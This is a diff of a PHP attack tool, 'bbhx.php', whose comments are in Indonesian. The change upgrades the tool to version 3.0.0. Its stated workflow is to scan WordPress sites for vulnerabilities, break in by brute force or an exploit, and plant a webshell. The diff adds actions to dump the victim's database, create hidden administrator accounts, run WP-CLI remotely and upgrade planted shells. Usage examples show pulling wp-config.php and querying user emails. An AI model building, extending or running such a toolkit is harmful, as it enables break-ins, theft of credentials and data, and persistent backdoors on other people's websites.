@@ -4,7 +4,7 @@
  *  =====================================
  *  Konsep: recon WordPress -> cari vuln -> masuk (brute / auth / vuln) -> bbhx (webshell)
  *
- *  Actions : scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | exploit | selftest
+ *  Actions : scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | dump | wpadmin | wpplugins | wpcli | upgrade | exploit | selftest
  *
  *  Contoh:
  *    php bbhx.php -u http://site.com
@@ -15,7 +15,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '2.9.0');
+define('BBHX_VERSION', '3.0.0');
 
 $G = [
     'color' => true,
@@ -57,12 +57,17 @@ function usage() {
     brute     Brute force login (xmlrpc multicall / wp-login)
     shell     Cari & pasang webshell (plugin unauth / login+upload / editor)
     cmd       Jalankan command lewat webshell      --cmd "id" [--cwd DIR]
-    panel     URL panel web shell v2 (terminal, files, database, PHP, info)
-    info      Info server + wp-config lewat shell v2 (JSON diringkas)
+    panel     URL panel web shell v3 (ber-key: terminal, files, database, PHP, info, WP)
+    info      Info server + wp-config lewat shell v3 (JSON diringkas)
     ls        Listing folder remote                --dir DIR
     pull      Download file remote                 --remote PATH [--out FILE]
     push      Upload file lokal ke remote          --local FILE [--remote PATH]
     sql       Query database via wp-config         --sql "SELECT ..."
+    dump      Dump database ke file SQL lokal      [--tables a,b] [--out FILE]
+    wpadmin   Bikin user WP (default administrator) [--wp-user U] [--wp-pass P] [--wp-role R]
+    wpplugins Daftar plugin WP + status aktif
+    wpcli     Jalankan WP-CLI di target            --cmd "plugin list"
+    upgrade   Upgrade shell lama di target jadi shell v3 (kunci baru)
     exploit   scan + shell sekaligus (auto)
     selftest  Tes internal tool
 
@@ -77,7 +82,14 @@ function usage() {
         --dir DIR         folder remote (action ls; default: cwd shell)
         --remote PATH     path file remote (pull: sumber; push: tujuan)
         --local FILE      file lokal (action push)
-        --out FILE        file lokal hasil pull (default: nama file remote)
+        --out FILE        file lokal hasil pull / dump
+        --tables a,b      dump: subset tabel (default semua)
+        --key KEY         kunci panel shell v3 (kalau tidak ada di state)
+        --force           upgrade: tulis ulang walau sudah v3 (kunci baru)
+        --wp-user LOGIN   wpadmin: login (default acak bbhx_<hex>)
+        --wp-pass PASS    wpadmin: password (default acak)
+        --wp-email EMAIL  wpadmin: email (default <login>@<host>.local)
+        --wp-role ROLE    wpadmin: role (default administrator)
         --shell-name N    nama webshell (default: bbhx.php)
         --shell-url URL   pakai shell yang sudah ada
         --timeout N       timeout HTTP (default 20)
@@ -104,6 +116,10 @@ function usage() {
     php bbhx.php -u http://site.com panel
     php bbhx.php -u http://site.com sql --sql "SELECT user_login,user_email FROM wp_users"
     php bbhx.php -u http://site.com pull --remote /var/www/html/wp-config.php --out wp-config.php
+    php bbhx.php -u http://site.com dump --out db.sql
+    php bbhx.php -u http://site.com wpadmin
+    php bbhx.php -u http://site.com wpcli --cmd "plugin list"
+    php bbhx.php -u http://site.com upgrade
     php bbhx.php -u http://site.com exploit -U admin -P admin123
 
 TXT;
@@ -115,13 +131,15 @@ function parse_args(array $argv) {
         'url' => null, 'path' => '', 'action' => null,
         'cmd' => null, 'shell' => 'bbhx.php', 'shell_url' => null,
         'cwd' => null, 'sql' => null, 'dir' => null, 'local' => null, 'remote' => null, 'out' => null,
+        'tables' => null, 'key' => null, 'force' => false,
+        'wp_user' => null, 'wp_pass' => null, 'wp_email' => null, 'wp_role' => null,
         'users' => [], 'pass' => [],
         'timeout' => 20, 'ua' => '',
         'json' => false, 'color' => true, 'debug' => false, 'help' => false,
         'pe_max' => 150000, 'pe_conc' => 40, 'pe_time' => 180, 'pe_alt' => false,
         'ap_url' => null, 'wpr_url' => null,
     ];
-    $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'panel', 'info', 'ls', 'pull', 'push', 'sql', 'exploit', 'selftest'];
+    $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'panel', 'info', 'ls', 'pull', 'push', 'sql', 'dump', 'wpadmin', 'wpplugins', 'wpcli', 'upgrade', 'exploit', 'selftest'];
     $i = 1; $n = count($argv);
     while ($i < $n) {
         $a = $argv[$i];
@@ -137,6 +155,13 @@ function parse_args(array $argv) {
         elseif ($a === '--local') { $opts['local'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--remote') { $opts['remote'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--out') { $opts['out'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--tables') { $opts['tables'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--key') { $opts['key'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--force') { $opts['force'] = true; }
+        elseif ($a === '--wp-user') { $opts['wp_user'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--wp-pass') { $opts['wp_pass'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--wp-email') { $opts['wp_email'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--wp-role') { $opts['wp_role'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--shell-name') { $opts['shell'] = (string) ($argv[++$i] ?? 'bbhx.php'); }
         elseif ($a === '--shell-url') { $opts['shell_url'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--timeout') { $opts['timeout'] = (int) ($argv[++$i] ?? 20); }
@@ -191,6 +216,11 @@ try {
         case 'pull':     cmd_pull($h, $opts); break;
         case 'push':     cmd_push($h, $opts); break;
         case 'sql':      cmd_sql($h, $opts); break;
+        case 'dump':     cmd_dump($h, $opts); break;
+        case 'wpadmin':  cmd_wpadmin($h, $opts); break;
+        case 'wpplugins': cmd_wpplugins($h, $opts); break;
+        case 'wpcli':    cmd_wpcli($h, $opts); break;
+        case 'upgrade':  cmd_upgrade($h, $opts); break;
         case 'exploit':  cmd_exploit($h, $opts); break;
         case 'selftest': cmd_selftest(); break;
         default: usage(); exit(1);
